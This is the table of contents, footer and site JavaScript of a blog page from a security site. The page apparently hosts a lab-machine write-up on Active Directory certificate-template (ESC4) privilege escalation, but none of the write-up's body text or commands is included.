+On this page</p><nav aria-label="Article contents"><ul><li class="depth-2"><a href="#overview">Overview</a></li><li class="depth-2"><a href="#notes">Notes</a></li><li class="depth-2"><a href="#machine-information">Machine Information</a></li><li class="depth-2"><a href="#enumeration">Enumeration</a></li><li class="depth-4"><a href="#nmap">Nmap</a></li><li class="depth-4"><a href="#shell-as-sa">Shell As sa</a></li><li class="depth-2"><a href="#initial-foothold">Initial Foothold</a></li><li class="depth-2"><a href="#privilege-escalation">Privilege Escalation</a></li><li class="depth-3"><a href="#adcs-enumeration">ADCS Enumeration</a></li><li class="depth-4"><a href="#issue-with--save-old">Issue with -save-old</a></li><li class="depth-4"><a href="#domain-not-specified">Domain Not Specified</a></li><li class="depth-4"><a href="#why-req-worked-but-template-didnt">Why req Worked But template Didn’t</a></li><li class="depth-4"><a href="#certipy-esc4-troubleshooting-summary">Certipy ESC4 Troubleshooting Summary</a></li><li class="depth-2"><a href="#key-takeaways">Key Takeaways</a></li></ul></nav><a class="to-top" href="#article-top"><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-arrow-up"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="m5 12 7-7 7 7" />
+  <path d="M12 19V5" />
+</svg>
+Back to top</a></div></aside></div><footer class="article-end"><div class="end-row"><a href="/blog/">All articles</a><a class="to-top" href="#article-top"><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-arrow-up"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="m5 12 7-7 7 7" />
+  <path d="M12 19V5" />
+</svg>
+Back to top</a></div><nav aria-label="Adjacent articles"><a href="/blog/active/"><span>Previous</span>Active</a></nav><section><h2>Related articles</h2><ul><li><a href="/blog/escape/">Escape</a></li></ul></section></footer><div class="reading-progress" aria-hidden="true" hidden></div><template id="code-tools"><div class="code-toolbar" data-pagefind-ignore><button type="button" class="copy-code"><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-copy"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <rect width="14" height="14" x="8" y="8" rx="2" ry="2" />
+  <path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2" />
+</svg>
+<span aria-live="polite">Copy code</span></button></div></template><dialog aria-label="Expanded image"><form method="dialog"><button type="button" data-zoom>Actual size</button> <button autofocus>Close image</button></form><div class="zoom-view"></div></dialog></div></main><footer class="site-footer"><div class="wrap footer-inner"><div><p><strong>HunterSploit</strong> · Security research and technical writing</p><p>© 2026 HunterSploit</p></div><nav class="link-row" aria-label="Footer"><a href="https://github.com/Hunter-Sploit">GitHub</a><a href="https://www.linkedin.com/in/huntersploit/">LinkedIn</a><a href="https://x.com/HunterSploit">X / Twitter</a></nav></div></footer><script type="module">var e=document.querySelector(`.theme-button`);if(e){let t=document.documentElement;e.hidden=!1,e.setAttribute(`aria-pressed`,String(t.dataset.theme===`light`)),e.addEventListener(`click`,()=>{let n=t.dataset.theme===`light`?`dark`:`light`;t.dataset.theme=n,e.setAttribute(`aria-pressed`,String(n===`light`));try{localStorage.setItem(`huntersploit-theme`,n)}catch{}})}var t=document.querySelector(`.mobile-nav`),n=t?.querySelector(`summary`);t&&n&&(t.addEventListener(`keydown`,e=>{e.key===`Escape`&&t.open&&(e.preventDefault(),t.open=!1,n.focus())}),document.addEventListener(`click`,e=>{t.open&&e.target instanceof Node&&!t.contains(e.target)&&(t.open=!1)}),t.addEventListener(`focusout`,e=>{e.relatedTarget instanceof Node&&!t.contains(e.relatedTarget)&&(t.open=!1)}));</script></body></html><script type="module">var e=document.querySelector(`.article-body`),t=document.querySelector(`#code-tools`),n={sh:`Shell`,bash:`Bash`,text:`Text`,plaintext:`Text`,js:`JavaScript`,ts:`TypeScript`,yml:`YAML`,yaml:`YAML`,py:`Python`,python:`Python`,json:`JSON`};for(let r of e.querySelectorAll(`pre`)){let e=r.querySelector(`code`)??r,i=document.createElement(`div`);i.className=`code-frame`,i.append(t.content.cloneNode(!0));let a=r.dataset.language||`Code`,o=Object.hasOwn(n,a)?n[a]:a,s=i.querySelector(`button`),c=s.querySelector(`span`);s.setAttribute(`aria-label`,`Copy code · `+o);let l;s.addEventListener(`click`,async()=>{clearTimeout(l);try{await navigator.clipboard.writeText(e.textContent??``),s.toggleAttribute(`data-success`,!0),c.textContent=`Copied`}catch{s.removeAttribute(`data-success`),c.textContent=`Copy failed`}l=window.setTimeout(()=>{c.textContent=`Copy code`,s.removeAttribute(`data-success`)},2200)}),r.before(i),i.append(r)}for(let t of e.querySelectorAll(`table`)){let e=document.createElement(`div`);e.className=`table-scroll`,e.setAttribute(`role`,`region`),e.setAttribute(`aria-label`,t.caption?.textContent||`Article table`),t.before(e),e.append(t),new ResizeObserver(()=>{e.tabIndex=e.scrollWidth>e.clientWidth?0:-1}).observe(e)}var r=document.querySelector(`.reader dialog`),i=r.querySelector(`.zoom-view`),a=r.querySelector(`[data-zoom]`);for(let t of e.querySelectorAll(`img`)){let e=t.closest(`picture`)??t,n=e.parentElement;if(n?.matches(`p`)&&n.childElementCount===1&&!n.textContent?.trim()){let r=document.createElement(`figure`);if(n.replaceWith(r),r.append(e),t.title){let e=document.createElement(`figcaption`);e.textContent=t.title,r.append(e)}}if(!r.showModal||t.closest(`a,button`))continue;let o=document.createElement(`button`);o.type=`button`,o.className=`expand-image`;let s=t.alt||t.title||`Article image`;o.setAttribute(`aria-label`,`Expand image: `+s),o.setAttribute(`aria-haspopup`,`dialog`),e.before(o),o.append(e),o.addEventListener(`click`,()=>{let e=new Image;e.src=t.currentSrc||t.src,e.alt=t.alt,i.replaceChildren(e),r.setAttribute(`aria-label`,s),a.textContent=`Actual size`,e.onclick=a.onclick=()=>{let t=e.classList.toggle(`actual-size`);a.textContent=t?`Fit image`:`Actual size`,i.tabIndex=t?0:-1},r.showModal(),r.addEventListener(`close`,()=>{i.replaceChildren(),a.onclick=null,i.tabIndex=-1,o.focus({preventScroll:!0})},{once:!0})})}var o=document.querySelector(`.toc-mobile`),s=[...document.querySelectorAll(`.toc-desktop nav a, .toc-mobile nav a`)],c=[...e.querySelectorAll(`h2[id], h3[id], h4[id]`)],l=document.querySelector(`.reading-progress`),u=document.querySelector(`.toc-sticky nav`),d=document.querySelector(`.site-header`),f;function p(){let t=parseFloat(getComputedStyle(document.documentElement).scrollPaddingTop)||d.offsetHeight,n=e.getBoundingClientRect(),r=(t-n.top)/Math.max(1,n.height-innerHeight+t);l.style.transform=`scaleX(`+Math.min(1,Math.max(0,r))+`)`;let i=scrollY+innerHeight>=document.documentElement.scrollHeight-2?c.at(-1):c.findLast(e=>e.getBoundingClientRect().top<=t+3);if(i!==f){f=i;for(let e of s)if(i&&decodeURIComponent(e.hash.slice(1))===i.id){if(e.setAttribute(`aria-current`,`location`),u?.contains(e)&&u.clientHeight&&!u.matches(`:focus-within`)){let t=e.getBoundingClientRect().top-u.getBoundingClientRect().top;(t<0||t+e.offsetHeight>u.clientHeight)&&(u.scrollTop+=t-u.clientHeight/2)}}else e.removeAttribute(`aria-current`)}}o?.querySelectorAll(`a`).forEach(e=>e.addEventListener(`click`,e=>{e.ctrlKey||e.metaKey||e.shiftKey||e.altKey||(o.open=!1)})),l.hidden=!1,addEventListener(`scroll`,p,{passive:!0}),addEventListener(`resize`,p),addEventListener(`hashchange`,p),new ResizeObserver(p).observe(e),p();</script>
